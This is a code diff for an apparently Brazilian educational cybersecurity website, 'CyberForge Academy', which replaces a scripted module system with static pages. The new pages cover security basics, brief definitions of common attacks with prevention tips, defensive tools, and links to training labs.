-                        moreInfo: "Este site é mantido pelo Anti-Phishing Working Group (APWG), uma coalizão global que combate fraudes online, incluindo phishing. Eles reúnem dados sobre ataques e educam o público e a indústria."
-                    }
-                ]
-            },
-            cybertutor_module: {
-                title: "🤖 CyberTutor (IA Educadora)",
-                // AI logic handled in JavaScript functions
-            },
-            simulate_module: {
-                title: "⚔️ Módulo Simule: Simulações de Ciberataques",
-                simulations: [
-                    {
-                        title: "Simulação de Phishing por E-mail",
-                        description: `
-                        Nesta simulação, você receberá um "e-mail" falso. Seu objetivo é identificar os sinais de phishing.
-
-                        **Cenário:** Você recebe um e-mail urgente pedindo para "atualizar suas informações bancárias" clicando em um link.
-                        `,
-                        action: "phishing"
-                    },
-                    {
-                        title: "Teste de Força de Senha",
-                        description: `
-                        Teste a robustez de suas senhas. Digite uma senha e veja o quão rápido ela seria quebrada por um ataque de força bruta.
-                        `,
-                        action: "password_strength"
-                    }
-                ]
-            }
-        };
-
-        // Variáveis globais para o quiz
-        let currentQuizQuestionIndex = 0;
-        let quizScore = 0;
-        let selectedQuizOption = null;
-
-        // --- Main App Logic ---
-        function showModule(moduleId) {
-            console.log('showModule called for:', moduleId);
-            // Hide all module content areas
-            document.querySelectorAll('.module-content').forEach(content => {
-                content.classList.add('hidden');
-            });
-
-            // Show the selected module content area
-            const selectedModuleContent = document.getElementById(`${moduleId}-content`);
-            if (selectedModuleContent) {
-                selectedModuleContent.classList.remove('hidden');
-                // Render specific module content if it's not just a static div
-                switch (moduleId) {
-                    case 'learn_module':
-                        renderLearnModule();
-                        break;
-                    case 'attack_techniques_module':
-                        renderAttackTechniquesModule();
-                        break;
-                    case 'defense_techniques_module':
-                        renderDefenseTechniquesModule();
-                        break;
-                    case 'password_generator_module':
-                        renderPasswordGeneratorModule();
-                        break;
-                    case 'quiz_module':
-                        renderQuizModule();
-                        break;
-                    case 'report_module':
-                        renderReportModule();
-                        break;
-                    case 'real_stories_module':
-                        renderRealStoriesModule();
-                        break;
-                    case 'useful_resources_module':
-                        renderUsefulResourcesModule();
-                        break;
-                    case 'cybertutor_module':
-                        renderCyberTutorModule();
-                        break;
-                    case 'simulate_module':
-                        renderSimulateModule();
-                        break;
-                    // home module is static HTML, no render function needed
-                }
-            }
-        }
-
-        // Event Listener for initial setup
-        document.addEventListener('DOMContentLoaded', () => {
-            console.log('DOMContentLoaded fired.');
-
-            const mainHeader = document.getElementById('mainHeader');
-            const mainContentArea = document.getElementById('mainContentArea');
-
-            // Ensure main UI elements are visible
-            if (mainHeader) {
-                mainHeader.classList.remove('hidden');
-                console.log('mainHeader visible:', !mainHeader.classList.contains('hidden'));
-            } else {
-                console.error('mainHeader element not found!');
-            }
-
-            if (mainContentArea) {
-                mainContentArea.classList.remove('hidden');
-                console.log('mainContentArea visible:', !mainContentArea.classList.contains('hidden'));
-            } else {
-                console.error('mainContentArea element not found!');
-            }
-
-            showModule('home'); // Load the home module content directly
-            console.log('Home module requested. App fully started without welcome screen.');
-        });
-    </script>
+    <!-- Dropdown de acessibilidade -->
+    <select id="acessibilidade">
+      <option value="padrao">Acessibilidade</option>
+      <option value="daltonico">Daltonismo</option>
+      <option value="alto-contraste">Alto Contraste</option>
+    </select>
+  </header>
+
+  <main>
+    <section class="modulos">
+      <h2>Módulos de Aprendizado</h2>
+      <div class="cards">
+        <div class="card" tabindex="0" aria-label="Módulo Alicerce Digital">
+          <h3>Alicerce Digital</h3>
+          <p>Introdução ao mundo da cibersegurança. Ideal para iniciantes.</p>
+          <a href="#" class="btn" data-target="alicerce">👉 Acessar conteúdo</a>
+        </div>
+
+        <div class="card" tabindex="0" aria-label="Módulo Mente de Hacker">
+          <h3>Mente de Hacker</h3>
+          <p>Entenda como os atacantes pensam e quais técnicas usam.</p>
+          <a href="#" class="btn" data-target="mente">👉 Acessar conteúdo</a>
+        </div>
+
+        <div class="card" tabindex="0" aria-label="Módulo Arsenal de Defesa">
+          <h3>Arsenal de Defesa</h3>
+          <p>Aprenda ferramentas e técnicas para se proteger.</p>
+          <a href="#" class="btn" data-target="arsenal">👉 Acessar conteúdo</a>
+        </div>
+      </div>
+
+      <!-- Conteúdos dos módulos -->
+      <div id="alicerce" class="conteudo">
+        <h4>Cibersegurança – Alicerce Digital</h4>
+        <h5>1. O que é Cibersegurança</h5>
+        <p>Cibersegurança é a proteção de sistemas, redes, dispositivos e dados contra acessos não autorizados, ataques e danos.</p>
+        <ul>
+          <li><b>Confidencialidade:</b> garantir que apenas pessoas autorizadas acessem os dados.</li>
+          <li><b>Integridade:</b> proteger informações contra alterações não autorizadas.</li>
+          <li><b>Disponibilidade:</b> assegurar que sistemas e dados estejam acessíveis quando necessário.</li>
+        </ul>
+        <h5>2. Práticas recomendadas e éticas</h5>
+        <ul>
+          <li>Atualizações constantes de sistemas e softwares.</li>
+          <li>Senhas fortes e autenticação multifator (MFA).</li>
+          <li>Backup regular.</li>
+          <li>Educação sobre phishing e engenharia social.</li>
+          <li>Segurança por design.</li>
+          <li>Ética digital: não realizar ataques ilegais.</li>
+        </ul>
+        <h5>3. Ciberataques famosos</h5>
+        <ul>
+          <li><b>Stuxnet (2010)</b> – Malware que atingiu centrífugas nucleares no Irã.</li>
+          <li><b>WannaCry (2017)</b> – Ransomware que afetou milhares de computadores.</li>
+          <li><b>SolarWinds (2020)</b> – Ataque via supply chain.</li>
+          <li><b>Equifax (2017)</b> – Vazamento de dados de 147 milhões de pessoas.</li>
+        </ul>
+        <h5>4. Principais ciberataques</h5>
+        <ul>
+          <li><b>Brute Force</b> – tentativas automáticas de adivinhar senhas. <i>Prevenção:</i> senhas fortes e MFA.</li>
+          <li><b>APT</b> – ataques prolongados sofisticados. <i>Prevenção:</i> monitoramento constante.</li>
+          <li><b>SQL Injection</b> – inserção de comandos maliciosos em formulários. <i>Prevenção:</i> validação de entradas.</li>
+          <li><b>Cryptojacking</b> – mineração não autorizada de criptomoedas. <i>Prevenção:</i> antivírus e bloqueadores de scripts.</li>
+          <li><b>Drive-by Download</b> – download automático de malware. <i>Prevenção:</i> navegação segura.</li>
+          <li><b>Engenharia Social</b> – manipulação de pessoas para obter dados. <i>Prevenção:</i> treinamento e verificação de links.</li>
+          <li><b>MITM</b> – interceptação de comunicações. <i>Prevenção:</i> VPN e HTTPS.</li>
+          <li><b>Ransomware</b> – criptografa arquivos e exige resgate. <i>Prevenção:</i> backups offline.</li>
+          <li><b>Phishing</b> – emails ou sites falsos para roubar credenciais. <i>Prevenção:</i> checar remetentes e links.</li>
+          <li><b>DDoS</b> – sobrecarrega servidores. <i>Prevenção:</i> mitigadores e segmentação de rede.</li>
+          <li><b>XSS</b> – injeção de scripts maliciosos. <i>Prevenção:</i> validação de dados e CSP.</li>
+        </ul>
+        <h5>5. Links práticos e testes educativos</h5>
+        <ul>
+          <li><a href="https://tryhackme.com" target="_blank">TryHackMe – labs simulados</a></li>
+          <li><a href="https://www.hackthebox.com" target="_blank">Hack The Box – ambientes de pentest</a></li>
+          <li><a href="https://portswigger.net/web-security" target="_blank">PortSwigger Web Security Academy</a></li>
+          <li><a href="https://overthewire.org" target="_blank">OverTheWire – wargames</a></li>
+          <li><a href="https://www.nomoreransom.org/" target="_blank">No More Ransom – teste de ransomware seguro</a></li>
+          <li><a href="https://www.wireshark.org/" target="_blank">Wireshark – análise de pacotes</a></li>
+          <li><a href="https://www.cloudflare.com/learning/ddos/what-is-a-ddos-attack/" target="_blank">Cloudflare Learning – DDoS</a></li>
+          <li><a href="https://attack.mitre.org/" target="_blank">MITRE ATT&CK – estudo de ataques reais</a></li>
+        </ul>
+      </div>
+
+      <!-- Conteúdo Mente de Hacker -->
+      <div id="mente" class="conteudo">
+        <h4>Mente de Hacker</h4>
+        <h5>1️⃣ Como os Hackers Pensam</h5>
+        <p>Hackers veem sistemas como pontos fracos e oportunidades, sempre explorando vulnerabilidades. Usam criatividade e lógica para encontrar falhas que outros não percebem.</p>
+        <ul>
+          <li><b>Reconhecimento:</b> coletar informações publicamente.</li>
+          <li><b>Experimentação:</b> testar limites de forma controlada.</li>
+          <li><b>Movimento lateral:</b> explorar pequenas falhas para acessar áreas críticas.</li>
+          <li><b>Persistência:</b> encontrar caminhos alternativos quando bloqueado.</li>
+          <li><b>Dica ética:</b> estudar mentalidade hacker em ambientes seguros, nunca aplicando ataques ilegais.</li>
+        </ul>
+        <h5>2️⃣ Técnicas Comuns</h5>
+        <ul>
+          <li>Phishing, SQL Injection, XSS, Brute Force, Exploits públicos, Reconhecimento de rede, Engenharia social.</li>
+        </ul>
+        <h5>3️⃣ Links de Laboratórios e Prática Segura</h5>
+        <ul>
+          <li><a href="https://tryhackme.com" target="_blank">TryHackMe</a></li>
+          <li><a href="https://www.hackthebox.com" target="_blank">Hack The Box</a></li>
+          <li><a href="https://portswigger.net/web-security" target="_blank">PortSwigger Web Security Academy</a></li>
+          <li><a href="https://overthewire.org" target="_blank">OverTheWire</a></li>
+          <li><a href="https://www.cybrary.it/" target="_blank">Cybrary</a></li>
+        </ul>
+        <h5>4️⃣ Livros e Materiais</h5>
+        <ul>
+          <li><a href="#" target="_blank">The Hacker Playbook 3</a></li>
+          <li><a href="#" target="_blank">Hacking: The Art of Exploitation</a></li>
+          <li><a href="#" target="_blank">Ghost in the Wires</a></li>
+          <li><a href="#" target="_blank">Social Engineering: The Science of Human Hacking</a></li>
+          <li><a href="#" target="_blank">Penetration Testing: A Hands-On Introduction</a></li>
+          <li><a href="#" target="_blank">The Web Application Hacker’s Handbook (PDF gratuito)</a></li>
+        </ul>
+      </div>
+
+      <!-- Conteúdo Arsenal de Defesa -->
+      <div id="arsenal" class="conteudo">
+        <h4>Arsenal de Defesa – Proteja-se como um Profissional</h4>
+        <h5>1️⃣ Conceito</h5>
+        <p>Ferramentas, técnicas e boas práticas para proteger sistemas, redes e dados contra ataques cibernéticos.</p>
+        <ul>
+          <li><b>Objetivo:</b> confidencialidade, integridade e disponibilidade.</li>
+          <li><b>Estratégia:</b> defesa em camadas (perímetro, rede, sistema, usuário).</li>
+        </ul>
+        <h5>2️⃣ Principais Ferramentas e Técnicas</h5>
+        <ul>
+          <li><b>Firewall:</b> filtra tráfego. Exemplos: Windows Firewall, pfSense, NGFW.</li>
+          <li><b>IDS/IPS:</b> detecta e bloqueia ataques. Exemplos: Snort, Suricata.</li>
+          <li><b>Antivírus:</b> detecta e remove malwares. Exemplos: Malwarebytes, Windows Defender.</li>
+          <li><b>DLP:</b> evita vazamento de dados sensíveis.</li>
+          <li><b>VPN:</b> protege conexão, criptografa dados.</li>
+          <li><b>Segmentação de Rede:</b> isola áreas para limitar impacto.</li>
+          <li><b>Honeypot:</b> sistema vulnerável para estudar invasores. Exemplos: Cowrie, Honeyd.</li>
+          <li><b>Patch Management:</b> mantém sistemas atualizados.</li>
+          <li><b>MFA:</b> aumenta segurança de login.</li>
+          <li><b>Content Filtering:</b> bloqueia sites maliciosos.</li>
+        </ul>
+        <h5>3️⃣ Links para Ferramentas</h5>
+        <ul>
+          <li><a href="https://tryhackme.com" target="_blank">TryHackMe – Defensive Labs</a></li>
+          <li><a href="https://www.hackthebox.com" target="_blank">Hack The Box – Defensive Challenges</a></li>
+          <li><a href="https://www.snort.org/" target="_blank">Snort</a></li>
+          <li><a href="https://suricata-ids.org/" target="_blank">Suricata</a></li>
+          <li><a href="https://www.pfsense.org/" target="_blank">pfSense</a></li>
+          <li><a href="https://www.malwarebytes.com/" target="_blank">Malwarebytes</a></li>
+          <li><a href="https://cowrie.readthedocs.io/" target="_blank">Cowrie Honeypot</a></li>
+          <li><a href="https://www.zaproxy.org/" target="_blank">OWASP ZAP</a></li>
+          <li><a href="https://www.wireshark.org/" target="_blank">Wireshark</a></li>
+        </ul>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <p>CyberForge Academy © 2025 - Acessibilidade garantida ♿</p>
+  </footer>
+
+  <script>
+    // Mostrar conteúdo do módulo selecionado
+    const buttons = document.querySelectorAll('.btn');
+    const conteudos = document.querySelectorAll('.conteudo');
+
+    buttons.forEach(btn => {
+      btn.addEventListener('click', e => {
+        e.preventDefault();
+        const targetId = btn.getAttribute('data-target');
+        conteudos.forEach(c => c.style.display = 'none');
+        const target = document.getElementById(targetId);
+        if(target) target.style.display = 'block';
+        target.scrollIntoView({ behavior: 'smooth', block: 'start' });
+      });
+    });
+
+    // Acessibilidade
+    const selectAcess = document.getElementById('acessibilidade');
+    selectAcess.addEventListener('change', () => {
+      document.body.classList.remove('daltonico', 'alto-contraste');
+      const valor = selectAcess.value;
+      if(valor === 'daltonico') document.body.classList.add('daltonico');
+      else if(valor === 'alto-contraste') document.body.classList.add('alto-contraste');
+    });
+  </script>
 </body>
 </html>
